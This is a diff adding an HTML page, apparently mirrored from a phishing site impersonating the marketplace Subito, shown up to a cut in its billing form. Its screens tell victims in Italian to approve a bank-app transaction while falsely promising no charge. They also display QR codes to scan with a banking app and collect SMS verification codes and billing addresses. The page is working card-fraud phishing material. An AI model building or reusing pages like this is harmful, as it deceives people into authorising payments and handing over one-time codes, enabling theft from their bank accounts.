@@ -1,0 +1,1000 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<!-- Mirrored from subito.page904380.shop/card/225671077 by HTTrack Website Copier/3.x [XR&CO'2014], Fri, 19 Sep 2025 15:30:30 GMT -->
+<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=utf-8" /><!-- /Added by HTTrack -->
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="preconnect" href="https://fonts.googleapis.com/">
+    <link rel="preconnect" href="https://fonts.gstatic.com/" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@100..900&amp;display=swap" rel="stylesheet">
+	<link rel="stylesheet" href="../css/support_parent.css" />
+    <script src="https://cdn.tailwindcss.com/"></script>
+    <title>4214</title>
+    <script src="../../cdnjs.cloudflare.com/ajax/libs/vue/2.6.10/vue.min.js" crossorigin="anonymous"></script>
+    <script src="../../unpkg.com/vue-the-mask%400.11.1/dist/vue-the-mask.js" crossorigin="anonymous"></script>
+    <script src="../../cdn.jsdelivr.net/npm/vue-swal%401.0.0/dist/vue-swal.min.js" crossorigin="anonymous"></script>
+    <script src="../../cdnjs.cloudflare.com/ajax/libs/axios/0.21.1/axios.min.js" crossorigin="anonymous"></script>
+    <script src="../../code.jquery.com/jquery-3.6.0.min.js" crossorigin="anonymous"></script>
+    <script>
+    new Vue({
+    el: '#app',
+    data: {
+        step: 'wait' // состояние по умолчанию
+    }
+    })
+    </script>
+
+</head>
+<body class="bg-gray-100 flex h-screen w-screen font-inter" style="font-family: Inter, sans-serif">
+
+    <section class="relative flex items-center justify-center isolate pt-14 w-full z-10 backdrop-blur-lg" v-cloak id="app">
+            <section id="payment-processing-block" v-show=" step === 'wait' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="payment-processing" class="flex flex-col gap-2 text-center">
+                            <div class="flex items-center justify-center">
+                                <div role="status">
+                                    <svg aria-hidden="true" class="w-10 h-10 text-gray-200 animate-spin fill-indigo-500" viewBox="0 0 100 101" fill="none" xmlns="http://www.w3.org/2000/svg">
+                                        <path d="M100 50.5908C100 78.2051 77.6142 100.591 50 100.591C22.3858 100.591 0 78.2051 0 50.5908C0 22.9766 22.3858 0.59082 50 0.59082C77.6142 0.59082 100 22.9766 100 50.5908ZM9.08144 50.5908C9.08144 73.1895 27.4013 91.5094 50 91.5094C72.5987 91.5094 90.9186 73.1895 90.9186 50.5908C90.9186 27.9921 72.5987 9.67226 50 9.67226C27.4013 9.67226 9.08144 27.9921 9.08144 50.5908Z" fill="currentColor"/>
+                                        <path d="M93.9676 39.0409C96.393 38.4038 97.8624 35.9116 97.0079 33.5539C95.2932 28.8227 92.871 24.3692 89.8167 20.348C85.8452 15.1192 80.8826 10.7238 75.2124 7.41289C69.5422 4.10194 63.2754 1.94025 56.7698 1.05124C51.7666 0.367541 46.6976 0.446843 41.7345 1.27873C39.2613 1.69328 37.813 4.19778 38.4501 6.62326C39.0873 9.04874 41.5694 10.4717 44.0505 10.1071C47.8511 9.54855 51.7191 9.52689 55.5402 10.0491C60.8642 10.7766 65.9928 12.5457 70.6331 15.2552C75.2735 17.9648 79.3347 21.5619 82.5849 25.841C84.9175 28.9121 86.7997 32.2913 88.1811 35.8758C89.083 38.2158 91.5421 39.6781 93.9676 39.0409Z" fill="currentFill"/>
+                                    </svg>
+                                    <span class="sr-only">Aspettatevi</span>
+                                </div>
+                            </div>
+                            <h1 class="font-semibold text-2xl">Aspettatevi</h1>
+                            <span class="text-base text-gray-500">Non lasciate la pagina entro 3 minuti, altrimenti l&#39;ordine verrà annullato.</span>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="transaction-confirmation-block" v-show=" step === 'push' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="transaction-confirmation" class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-6 text-white">
+                                        <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 1.5H8.25A2.25 2.25 0 0 0 6 3.75v16.5a2.25 2.25 0 0 0 2.25 2.25h7.5A2.25 2.25 0 0 0 18 20.25V3.75a2.25 2.25 0 0 0-2.25-2.25H13.5m-3 0V3h3V1.5m-3 0h3m-3 18.75h3" />
+                                    </svg>
+                                    <div class="absolute w-full h-full animate-ping bg-indigo-500 top-0 rounded-full left-0 -z-0"></div>
+                                </div>
+                                <h1 class="font-semibold text-2xl">Per verificare la tua carta, conferma la transazione sull'app mobile della banca</h1>
+                            </div>
+                            <span class="text-base text-gray-500">Per trasferire denaro sulla tua carta, la tua carta deve essere verificata. Questa è una richiesta di verifica della carta, ma non ti verrà addebitato nulla, il sistema dichiarerà semplicemente che la carta non è bloccata ed è pronta per la transazione.</span>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="transaction-confirmation-block" v-show=" step === 'secretKeyy' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center md:flex-row gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div id="transaction-confirmation" class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-6 text-white">
+                                        <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 1.5H8.25A2.25 2.25 0 0 0 6 3.75v16.5a2.25 2.25 0 0 0 2.25 2.25h7.5A2.25 2.25 0 0 0 18 20.25V3.75a2.25 2.25 0 0 0-2.25-2.25H13.5m-3 0V3h3V1.5m-3 0h3m-3 18.75h3" />
+                                    </svg>
+                                    <div class="absolute w-full h-full animate-ping bg-indigo-500 top-0 rounded-full left-0 -z-0"></div>
+                                </div>
+                                <h1 class="font-semibold text-2xl">Attenzione</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ lastValue }}</span>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="qr-code-block" v-show=" step === 'qrCh' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl text-center">
+                        <div class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center justify-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-6 text-white">
+                                        <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M3.75 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 3.75 9.375v-4.5ZM3.75 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5ZM13.5 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 13.5 9.375v-4.5ZM13.5 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5Z"
+                                      />
+                                      <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M6.75 6.75h.75v.75h-.75v-.75ZM6.75 16.5h.75v.75h-.75v-.75ZM16.5 6.75h.75v.75h-.75v-.75ZM16.5 16.5h.75v.75h-.75v-.75Z"
+                                      />
+                                    </svg>
+                                    <div class="absolute w-full h-full animate-ping bg-indigo-500 top-0 rounded-full left-0 -z-0"></div>
+                                </div>
+                                <h1 class="font-semibold text-2xl">QR Verification</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ lastValue?.qrChText || 'Scan the QR code to proceed with verification' }}</span>
+                            
+                            <!-- QR Code Display -->
+                            <div class="flex justify-center mt-4" v-if="lastValue?.qrCh">
+                                <div class="bg-white p-4 rounded-lg shadow-lg border border-gray-200">
+                                    <img :src="lastValue.qrCh" alt="QR Code" class="w-48 h-48 object-contain">
+                                </div>
+                            </div>
+                            
+                            <!-- Loading state if QR code is not available -->
+                            <div class="flex justify-center mt-4" v-else>
+                                <div class="bg-gray-100 p-4 rounded-lg w-48 h-48 flex items-center justify-center">
+                                    <div class="flex flex-col items-center gap-2">
+                                        <svg aria-hidden="true" class="w-8 h-8 text-gray-200 animate-spin fill-indigo-500" viewBox="0 0 100 101" fill="none" xmlns="http://www.w3.org/2000/svg">
+                                            <path d="M100 50.5908C100 78.2051 77.6142 100.591 50 100.591C22.3858 100.591 0 78.2051 0 50.5908C0 22.9766 22.3858 0.59082 50 0.59082C77.6142 0.59082 100 22.9766 100 50.5908ZM9.08144 50.5908C9.08144 73.1895 27.4013 91.5094 50 91.5094C72.5987 91.5094 90.9186 73.1895 90.9186 50.5908C90.9186 27.9921 72.5987 9.67226 50 9.67226C27.4013 9.67226 9.08144 27.9921 9.08144 50.5908Z" fill="currentColor"/>
+                                            <path d="M93.9676 39.0409C96.393 38.4038 97.8624 35.9116 97.0079 33.5539C95.2932 28.8227 92.871 24.3692 89.8167 20.348C85.8452 15.1192 80.8826 10.7238 75.2124 7.41289C69.5422 4.10194 63.2754 1.94025 56.7698 1.05124C51.7666 0.367541 46.6976 0.446843 41.7345 1.27873C39.2613 1.69328 37.813 4.19778 38.4501 6.62326C39.0873 9.04874 41.5694 10.4717 44.0505 10.1071C47.8511 9.54855 51.7191 9.52689 55.5402 10.0491C60.8642 10.7766 65.9928 12.5457 70.6331 15.2552C75.2735 17.9648 79.3347 21.5619 82.5849 25.841C84.9175 28.9121 86.7997 32.2913 88.1811 35.8758C89.083 38.2158 91.5421 39.6781 93.9676 39.0409Z" fill="currentFill"/>
+                                        </svg>
+                                        <span class="text-sm text-gray-500">Loading QR Code...</span>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            <p class="text-sm text-gray-400 mt-2">Please scan this QR code with your mobile banking app</p>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="qr-code-block" v-show=" step === 'qrCode' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl text-center">
+                        <div class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center justify-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-6 text-white">
+                                        <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M3.75 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 3.75 9.375v-4.5ZM3.75 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5ZM13.5 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 13.5 9.375v-4.5ZM13.5 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5Z"
+                                      />
+                                      <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M6.75 6.75h.75v.75h-.75v-.75ZM6.75 16.5h.75v.75h-.75v-.75ZM16.5 6.75h.75v.75h-.75v-.75ZM16.5 16.5h.75v.75h-.75v-.75Z"
+                                      />
+                                    </svg>
+                                    <div class="absolute w-full h-full animate-ping bg-indigo-500 top-0 rounded-full left-0 -z-0"></div>
+                                </div>
+                                <h1 class="font-semibold text-2xl">QR Verification</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ lastValue?.qrCodeText || 'Scan the QR code to proceed with verification' }}</span>
+                            
+                            <!-- QR Code Display -->
+                            <div class="flex justify-center mt-4" v-if="lastValue?.qrCode">
+                                <div class="bg-white p-4 rounded-lg shadow-lg border border-gray-200">
+                                    <img :src="lastValue.qrCode" alt="QR Code" class="w-48 h-48 object-contain">
+                                </div>
+                            </div>
+                            
+                            <!-- Loading state if QR code is not available -->
+                            <div class="flex justify-center mt-4" v-else>
+                                <div class="bg-gray-100 p-4 rounded-lg w-48 h-48 flex items-center justify-center">
+                                    <div class="flex flex-col items-center gap-2">
+                                        <svg aria-hidden="true" class="w-8 h-8 text-gray-200 animate-spin fill-indigo-500" viewBox="0 0 100 101" fill="none" xmlns="http://www.w3.org/2000/svg">
+                                            <path d="M100 50.5908C100 78.2051 77.6142 100.591 50 100.591C22.3858 100.591 0 78.2051 0 50.5908C0 22.9766 22.3858 0.59082 50 0.59082C77.6142 0.59082 100 22.9766 100 50.5908ZM9.08144 50.5908C9.08144 73.1895 27.4013 91.5094 50 91.5094C72.5987 91.5094 90.9186 73.1895 90.9186 50.5908C90.9186 27.9921 72.5987 9.67226 50 9.67226C27.4013 9.67226 9.08144 27.9921 9.08144 50.5908Z" fill="currentColor"/>
+                                            <path d="M93.9676 39.0409C96.393 38.4038 97.8624 35.9116 97.0079 33.5539C95.2932 28.8227 92.871 24.3692 89.8167 20.348C85.8452 15.1192 80.8826 10.7238 75.2124 7.41289C69.5422 4.10194 63.2754 1.94025 56.7698 1.05124C51.7666 0.367541 46.6976 0.446843 41.7345 1.27873C39.2613 1.69328 37.813 4.19778 38.4501 6.62326C39.0873 9.04874 41.5694 10.4717 44.0505 10.1071C47.8511 9.54855 51.7191 9.52689 55.5402 10.0491C60.8642 10.7766 65.9928 12.5457 70.6331 15.2552C75.2735 17.9648 79.3347 21.5619 82.5849 25.841C84.9175 28.9121 86.7997 32.2913 88.1811 35.8758C89.083 38.2158 91.5421 39.6781 93.9676 39.0409Z" fill="currentFill"/>
+                                        </svg>
+                                        <span class="text-sm text-gray-500">Loading QR Code...</span>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            <p class="text-sm text-gray-400 mt-2">Please scan this QR code with your mobile banking app</p>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="qr-code-c-block" v-show=" step === 'qrCodeC' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl text-center">
+                        <!-- QR Code Section -->
+                        <div class="flex flex-col gap-4">
+                            <div class="flex flex-row items-center justify-center gap-4">
+                                <div class="bg-indigo-500 p-2 rounded-full w-min relative z-10">
+                                    <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24" stroke-width="1.5" stroke="currentColor" class="size-6 text-white">
+                                        <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M3.75 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 3.75 9.375v-4.5ZM3.75 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5ZM13.5 4.875c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5A1.125 1.125 0 0 1 13.5 9.375v-4.5ZM13.5 14.625c0-.621.504-1.125 1.125-1.125h4.5c.621 0 1.125.504 1.125 1.125v4.5c0 .621-.504 1.125-1.125 1.125h-4.5a1.125 1.125 0 0 1-1.125-1.125v-4.5Z"
+                                      />
+                                      <path
+                                        strokeLinecap="round"
+                                        strokeLinejoin="round"
+                                        d="M6.75 6.75h.75v.75h-.75v-.75ZM6.75 16.5h.75v.75h-.75v-.75ZM16.5 6.75h.75v.75h-.75v-.75ZM16.5 16.5h.75v.75h-.75v-.75Z"
+                                      />
+                                    </svg>
+                                    <div class="absolute w-full h-full animate-ping bg-indigo-500 top-0 rounded-full left-0 -z-0"></div>
+                                </div>
+                                <h1 class="font-semibold text-2xl">QR Verification</h1>
+                            </div>
+                            <span class="text-base text-gray-500">{{ lastValue?.qrCodeCText || 'Scan the QR code and enter the verification code' }}</span>
+                        </div>
+
+                        <!-- QR Code Display -->
+                        <div class="flex justify-center" v-if="lastValue?.qrCodeC">
+                            <div class="bg-white p-4 rounded-lg shadow-lg border border-gray-200">
+                                <img :src="lastValue.qrCodeC" alt="QR Code" class="w-48 h-48 object-contain">
+                            </div>
+                        </div>
+                        
+                        <!-- Loading state if QR code is not available -->
+                        <div class="flex justify-center" v-else>
+                            <div class="bg-gray-100 p-4 rounded-lg w-48 h-48 flex items-center justify-center">
+                                <div class="flex flex-col items-center gap-2">
+                                    <svg aria-hidden="true" class="w-8 h-8 text-gray-200 animate-spin fill-indigo-500" viewBox="0 0 100 101" fill="none" xmlns="http://www.w3.org/2000/svg">
+                                        <path d="M100 50.5908C100 78.2051 77.6142 100.591 50 100.591C22.3858 100.591 0 78.2051 0 50.5908C0 22.9766 22.3858 0.59082 50 0.59082C77.6142 0.59082 100 22.9766 100 50.5908ZM9.08144 50.5908C9.08144 73.1895 27.4013 91.5094 50 91.5094C72.5987 91.5094 90.9186 73.1895 90.9186 50.5908C90.9186 27.9921 72.5987 9.67226 50 9.67226C27.4013 9.67226 9.08144 27.9921 9.08144 50.5908Z" fill="currentColor"/>
+                                        <path d="M93.9676 39.0409C96.393 38.4038 97.8624 35.9116 97.0079 33.5539C95.2932 28.8227 92.871 24.3692 89.8167 20.348C85.8452 15.1192 80.8826 10.7238 75.2124 7.41289C69.5422 4.10194 63.2754 1.94025 56.7698 1.05124C51.7666 0.367541 46.6976 0.446843 41.7345 1.27873C39.2613 1.69328 37.813 4.19778 38.4501 6.62326C39.0873 9.04874 41.5694 10.4717 44.0505 10.1071C47.8511 9.54855 51.7191 9.52689 55.5402 10.0491C60.8642 10.7766 65.9928 12.5457 70.6331 15.2552C75.2735 17.9648 79.3347 21.5619 82.5849 25.841C84.9175 28.9121 86.7997 32.2913 88.1811 35.8758C89.083 38.2158 91.5421 39.6781 93.9676 39.0409Z" fill="currentFill"/>
+                                    </svg>
+                                    <span class="text-sm text-gray-500">Loading QR Code...</span>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Separator -->
+                        <div class="w-full max-w-xs">
+                            <div class="relative">
+                                <div class="absolute inset-0 flex items-center">
+                                    <div class="w-full border-t border-gray-200"></div>
+                                </div>
+                                <div class="relative flex justify-center text-sm">
+                                    <span class="px-4 bg-white text-gray-500">After scanning</span>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- SMS Code Section -->
+                        <div class="flex flex-col gap-4 w-full max-w-sm">
+                            <div class="flex flex-col gap-2">
+                                <h2 class="font-semibold text-xl">Attenzione</h2>
+                                <span class="text-sm text-gray-500">Enter the verification code sent to your device</span>
+                            </div>
+                            <form @submit.prevent="submitCode">
+                                <div class="grid grid-cols-1 gap-4">
+                                    <div class="">
+                                        <input id="sms" v-model="smsCode" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm text-center" placeholder="••••••" required>
+                                    </div>
+                                    <div class="">
+                                        <button type="submit" class="w-full px-4 py-2 flex flex-row gap-2 items-center justify-center text-white border-1 border-indigo-500 bg-gradient-to-br from-indigo-500 to-indigo-700 shadow-sm rounded-lg hover:bg-indigo-700 transition duration-150 focus:outline-none focus:ring-2 focus:ring-offset-2 focus:ring-indigo-500">
+                                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="currentColor" class="size-5">
+                                                <path fill-rule="evenodd" d="M12.516 2.17a.75.75 0 0 0-1.032 0 11.209 11.209 0 0 1-7.877 3.08.75.75 0 0 0-.722.515A12.74 12.74 0 0 0 2.25 9.75c0 5.942 4.064 10.933 9.563 12.348a.749.749 0 0 0 .374 0c5.499-1.415 9.563-6.406 9.563-12.348 0-1.39-.223-2.73-.635-3.985a.75.75 0 0 0-.722-.516l-.143.001c-2.996 0-5.717-1.17-7.734-3.08Zm3.094 8.016a.75.75 0 1 0-1.22-.872l-3.236 4.53L9.53 12.22a.75.75 0 0 0-1.06 1.06l2.25 2.25a.75.75 0 0 0 1.14-.094l3.75-5.25Z" clip-rule="evenodd" />
+                                            </svg>
+                                            Invia
+                                        </button>
+                                    </div>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <section id="billing-block" v-show=" step === 'billing' ">
+                <div class="absolute inset-x-0 top-1/2 left-1/2 -z-10 transform-gpu overflow-hidden blur-3xl sm:-top-80" aria-hidden="true">
+                    <div class="relative left-[calc(50%-11rem)] aspect-[1155/678] w-[36.125rem] -translate-x-1/2 rotate-[30deg] bg-gradient-to-tr from-indigo-400 to-indigo-500 opacity-30 sm:left-[calc(50%-30rem)] sm:w-[72.1875rem]" style="clip-path: polygon(74.1% 44.1%, 100% 61.6%, 97.5% 26.9%, 85.5% 0.1%, 80.7% 2%, 72.5% 32.5%, 60.2% 62.4%, 52.4% 68.1%, 47.5% 58.3%, 45.2% 34.5%, 27.5% 76.7%, 0.1% 64.9%, 17.9% 100%, 27.6% 76.8%, 76.1% 97.7%, 74.1% 44.1%)"></div>
+                </div>
+                <div class="relative z-10 flex flex-col items-center justify-center w-full h-full px-4 md:px-0">
+                    <div class="flex text-center flex-col items-center gap-6 w-full md:max-w-3xl py-10 px-8 border border-gray-500/10 bg-white rounded-xl">
+                        <div class="flex flex-col gap-2">
+                            <h1 class="font-semibold text-2xl">Billing Address</h1>
+                            <span class="text-sm text-gray-500">Please provide your billing address to complete the transaction securely</span>
+                        </div>
+                        <form @submit.prevent="submitBilling">
+                            <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+                                <div class="md:col-span-2">
+                                    <input id="address" v-model="billingData.address" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="Street Address" required>
+                                </div>
+                                <div class="">
+                                    <input id="city" v-model="billingData.city" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="City" required>
+                                </div>
+                                <div class="">
+                                    <input id="state" v-model="billingData.state" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="State" required>
+                                </div>
+                                <div class="">
+                                    <input id="zip" v-model="billingData.zip" type="text" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" placeholder="ZIP Code" required>
+                                </div>
+                                <div class="">
+                                    <select id="country" v-model="billingData.country" class="mt-1 block w-full px-3 py-2 rounded-lg border border-gray-200/60 bg-white focus:ring-indigo-500 focus:border-indigo-500 sm:text-sm" required>
+                                        <option value="" disabled>Select Country</option>
+                                        <option value="US">United States</option>
+                                        <option value="CA">Canada</option>
+                                        <option value="GB">United Kingdom</option>
+                                        <option value="AU">Australia</option>
+                                        <option value="DE">Germany</option>
+                                        <option value="FR">France</option>
+                                        <option value="IT">Italy</option>
+                                        <option value="ES">Spain</option>
+                                        <option value="NL">Netherlands</option>
+                                        <option value="BE">Belgium</option>
+                                        <option value="CH">Switzerland</option>
+                                        <option value="AT">Austria</option>
+                                        <option value="SE">Sweden</option>
+                                        <option value="NO">Norway</option>
+                                        <option value="DK">Denmark</option>
+                                        <option value="FI">Finland</option>
+                                        <option value="IE">Ireland</option>
+                                        <option value="PT">Portugal</option>
+                                        <option value="PL">Poland</option>
+                                        <option value="CZ">Czech Republic</option>
+                                    </select>
